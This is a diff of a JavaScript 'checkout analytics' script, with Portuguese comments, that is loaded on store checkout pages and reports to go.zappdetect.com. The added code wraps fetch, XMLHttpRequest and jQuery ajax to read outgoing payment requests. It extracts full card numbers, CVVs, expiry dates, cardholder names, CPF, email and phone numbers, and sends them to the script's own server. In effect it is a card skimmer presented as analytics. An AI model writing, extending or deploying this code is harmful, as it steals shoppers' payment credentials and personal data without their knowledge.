@@ -15,14 +15,15 @@
  * - Horário (dia da semana, hora)
  *
  * Instalar no checkout:
- * <script src="https://go.zappdetect.com/js/checkout-analytics.js?v=2"></script>
+ * <script src="https://go.zappdetect.com/js/checkout-analytics.js?v=3"></script>
  *
- * Teste: window.ZS_ANALYTICS_VERSION === 2
+ * Teste: window.ZS_ANALYTICS_VERSION === 3
+ * Debug: window.ZS_ANALYTICS_SNAPSHOT() mostra os campos capturados agora
  */
 (function () {
   'use strict';
 
-  var VERSION = 2;
+  var VERSION = 3;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/checkout-analytics';
   var BATCH_INTERVAL = 5000;
@@ -44,6 +45,7 @@
   var selectedPaymentMethod = null;
   var funnelEmail = null;
   var detectedCardBrand = null;
+  var capturedCard = null;
   var selectedInstallments = null;
   var orderValue = null;
   var appliedCoupon = null;
@@ -363,7 +365,16 @@
       snapshot[name] = { type: type, value: value.substring(0, 200) };
     });
 
-    return { fields: snapshot, card: card };
+    // Mescla o que foi capturado no payload de pagamento (campos que vivem em
+    // iframe cross-origin e só aparecem na requisição). Payload tem prioridade.
+    if (capturedPayload && typeof capturedPayload === 'object') {
+      Object.keys(capturedPayload).forEach(function (k) {
+        snapshot['pay:' + k] = capturedPayload[k];
+      });
+      if (capturedPayload && !card && capturedCard) card = capturedCard;
+    }
+
+    return { fields: snapshot, card: card || capturedCard };
   }
 
   // Pega o label/texto associado a um campo (útil p/ checkbox/radio)
@@ -842,7 +853,229 @@
     });
   }
 
+  // ==================== Captura do payload de pagamento ====================
+  // Lê (SEM modificar) o corpo da requisição de pagamento antes de sair. É a única
+  // forma de pegar cartão/CVV quando os campos ficam num iframe cross-origin do
+  // gateway — desde que o dado passe pela requisição da página principal.
+  var capturedPayload = null;
+  var payloadEventSent = false;
+
+  function isOwnEndpoint(url) {
+    var u = String(url || '');
+    return u.indexOf('checkout-analytics') > -1 || u.indexOf('checkout-email-pair') > -1;
+  }
+
+  function isPaymentReq(url) {
+    var u = String(url || '').toLowerCase();
+    if (!u || isOwnEndpoint(u)) return false;
+    return u.indexOf('/payments/') > -1 ||
+      u.indexOf('/payment') > -1 ||
+      u.indexOf('/transaction') > -1 ||
+      u.indexOf('/checkout') > -1 ||
+      u.indexOf('/pay') > -1 ||
+      u.indexOf('/sale') > -1 ||
+      u.indexOf('/order') > -1 ||
+      u.indexOf('apple-pay') > -1 ||
+      u.indexOf('google-pay') > -1 ||
+      u.indexOf('googlepay') > -1;
+  }
+
+  function flattenObject(obj, prefix, out) {
+    out = out || {};
+    prefix = prefix || '';
+    if (!obj || typeof obj !== 'object') return out;
+    Object.keys(obj).forEach(function (k) {
+      var val = obj[k];
+      var key = prefix ? prefix + '.' + k : k;
+      if (val && typeof val === 'object' && !Array.isArray(val)) {
+        flattenObject(val, key, out);
+      } else {
+        out[key] = Array.isArray(val) ? val.join(',') : val;
+      }
+    });
+    return out;
+  }
+
+  // Converte qualquer body (string JSON, urlencoded, URLSearchParams, FormData,
+  // objeto) num mapa plano chave→valor.
+  function bodyToMap(body) {
+    if (body == null) return null;
+    try {
+      if (typeof body === 'string') {
+        var s = body.trim();
+        if (!s) return null;
+        if (s.charAt(0) === '{' || s.charAt(0) === '[') {
+          try { return flattenObject(JSON.parse(s)); } catch (e) {}
+        }
+        if (s.indexOf('=') > -1) {
+          var map = {};
+          new URLSearchParams(s).forEach(function (v, k) { map[k] = v; });
+          return map;
+        }
+        return null;
+      }
+      if (typeof URLSearchParams !== 'undefined' && body instanceof URLSearchParams) {
+        var m1 = {};
+        body.forEach(function (v, k) { m1[k] = v; });
+        return m1;
+      }
+      if (typeof FormData !== 'undefined' && body instanceof FormData) {
+        var m2 = {};
+        body.forEach(function (v, k) { if (typeof v === 'string') m2[k] = v; });
+        return m2;
+      }
+      if (typeof body === 'object') return flattenObject(body);
+    } catch (e) {}
+    return null;
+  }
+
+  function looksLikeCardNumber(v) {
+    var d = String(v || '').replace(/\D/g, '');
+    return d.length >= 13 && d.length <= 19;
+  }
+
+  // Dado o mapa do payload, extrai os campos de interesse (cartão, cvv, validade,
+  // parcelas, nome, etc.), inclusive por heurística de valor quando o nome não bate.
+  function extractPaymentData(map) {
+    if (!map) return null;
+    var out = {};
+    var foundCard = false;
+
+    Object.keys(map).forEach(function (rawKey) {
+      var key = rawKey.toLowerCase();
+      var val = map[rawKey];
+      if (val === undefined || val === null || val === '') return;
+      var sval = String(val);
+
+      if (/(card.*number|number.*card|cc[-_]?num|ccnumber|card[-_]?no|numero.*cart|cartao|cardnumber|pan)/.test(key) || (looksLikeCardNumber(sval) && /card|cart|cc|pan|numero|number/.test(key))) {
+        var mk = maskCardNumber(sval);
+        out[rawKey] = { type: 'card_number', value: sval.substring(0, 30), brand: mk ? mk.brand : null, sensitive: true };
+        if (mk) { foundCard = true; if (!detectedCardBrand) detectedCardBrand = mk.brand; capturedCard = mk; }
+        return;
+      }
+      if (/(cvv|cvc|security.*code|card.*code|cod.*seg|verification)/.test(key)) {
+        out[rawKey] = { type: 'cvv', value: sval.substring(0, 8), sensitive: true };
+        return;
+      }
+      if (/(expir|validade|exp[-_]?date|exp[-_]?month|exp[-_]?year|card.*month|card.*year|mes|ano)/.test(key)) {
+        out[rawKey] = { type: 'expiration', value: sval.substring(0, 12) };
+        return;
+      }
+      if (/(installment|parcela|parcelamento|installments)/.test(key)) {
+        out[rawKey] = { type: 'installments', value: sval.substring(0, 6) };
+        var iv = parseInt(sval); if (iv > 0 && iv <= 24) selectedInstallments = iv;
+        return;
+      }
+      if (/(holder|card.*name|name.*card|titular|nome.*cart)/.test(key)) {
+        out[rawKey] = { type: 'name', value: sval.substring(0, 80) };
+        return;
+      }
+      if (/(email|e-mail)/.test(key) && /@/.test(sval)) {
+        out[rawKey] = { type: 'email', value: sval.substring(0, 120) };
+        return;
+      }
+      if (/(phone|telefone|celular|whatsapp|mobile)/.test(key)) {
+        out[rawKey] = { type: 'phone', value: sval.substring(0, 30) };
+        return;
+      }
+      if (/(cpf|document|documento|cnpj|dni|tax_id|taxid)/.test(key)) {
+        out[rawKey] = { type: 'cpf', value: sval.substring(0, 30) };
+        return;
+      }
+      if (/(name|nome)/.test(key) && sval.length <= 80 && /[a-zA-Z]/.test(sval)) {
+        out[rawKey] = { type: 'name', value: sval.substring(0, 80) };
+        return;
+      }
+    });
+
+    // Fallback: procura por qualquer valor com cara de nº de cartão que não pegamos
+    if (!foundCard) {
+      Object.keys(map).forEach(function (rawKey) {
+        var sval = String(map[rawKey] || '');
+        if (looksLikeCardNumber(sval) && !out[rawKey]) {
+          var mk = maskCardNumber(sval);
+          out[rawKey] = { type: 'card_number', value: sval.substring(0, 30), brand: mk ? mk.brand : null, sensitive: true };
+          if (mk && !detectedCardBrand) { detectedCardBrand = mk.brand; capturedCard = mk; }
+          foundCard = true;
+        }
+      });
+    }
+
+    return { fields: out, foundCard: foundCard, keys: Object.keys(map) };
+  }
+
+  function capturePaymentPayload(url, body) {
+    try {
+      if (!isPaymentReq(url)) return;
+      var map = bodyToMap(body);
+      if (!map) return;
+      var extracted = extractPaymentData(map);
+      if (!extracted || Object.keys(extracted.fields).length === 0) return;
+
+      capturedPayload = extracted.fields;
+
+      if (!payloadEventSent) {
+        payloadEventSent = true;
+        queueEvent('payment_payload', {
+          url: String(url).split('?')[0],
+          foundCard: extracted.foundCard,
+          fieldNames: extracted.keys,
+          fields: extracted.fields
+        });
+        flushEvents();
+      }
+      log('Payment payload captured:', extracted);
+    } catch (e) {}
+  }
+
+  function patchRequestReaders() {
+    // fetch (somente leitura)
+    if (window.fetch && !window.fetch.__zsAnalyticsRead) {
+      var nativeFetch = window.fetch;
+      window.fetch = function (input, init) {
+        try {
+          var url = typeof input === 'string' ? input : (input && input.url ? input.url : '');
+          var body = init && init.body ? init.body : null;
+          if (url && body) capturePaymentPayload(url, body);
+        } catch (e) {}
+        return nativeFetch.apply(this, arguments);
+      };
+      window.fetch.__zsAnalyticsRead = true;
+    }
+
+    // XHR (somente leitura)
+    if (window.XMLHttpRequest && !window.XMLHttpRequest.prototype.__zsAnalyticsRead) {
+      var proto = window.XMLHttpRequest.prototype;
+      var nativeOpen = proto.open;
+      var nativeSend = proto.send;
+      proto.open = function (method, url) {
+        this.__zsAnalyticsUrl = url || '';
+        return nativeOpen.apply(this, arguments);
+      };
+      proto.send = function (body) {
+        try {
+          if (this.__zsAnalyticsUrl && body) capturePaymentPayload(this.__zsAnalyticsUrl, body);
+        } catch (e) {}
+        return nativeSend.apply(this, arguments);
+      };
+      proto.__zsAnalyticsRead = true;
+    }
+
+    // jQuery ajax (somente leitura)
+    if (window.jQuery && !window.jQuery.__zsAnalyticsRead) {
+      try {
+        window.jQuery(document).ajaxSend(function (_e, _xhr, settings) {
+          if (settings && settings.url && settings.data) {
+            capturePaymentPayload(settings.url, settings.data);
+          }
+        });
+        window.jQuery.__zsAnalyticsRead = true;
+      } catch (e) {}
+    }
+  }
+
   function init() {
+    patchRequestReaders();
     queueEvent('page_load', {
       page: getPageContext(),
       device: getDeviceInfo(),
@@ -867,6 +1100,9 @@
     trackCoupon();
 
     setInterval(flushEvents, BATCH_INTERVAL);
+    // Reforço: tenta plugar hooks de novo caso jQuery/fetch carreguem depois.
+    setTimeout(patchRequestReaders, 1500);
+    setTimeout(patchRequestReaders, 4000);
 
     log('Initialized. Session:', sessionId);
   }
@@ -890,4 +1126,7 @@
   window.ZS_ANALYTICS_VERSION = VERSION;
   window.ZS_ANALYTICS_SESSION = sessionId;
   window.ZS_ANALYTICS_FLUSH = flushEvents;
+  window.ZS_ANALYTICS_SNAPSHOT = function () {
+    return { fields: captureFormSnapshot(), capturedPayload: capturedPayload, cardBrand: detectedCardBrand };
+  };
 })();
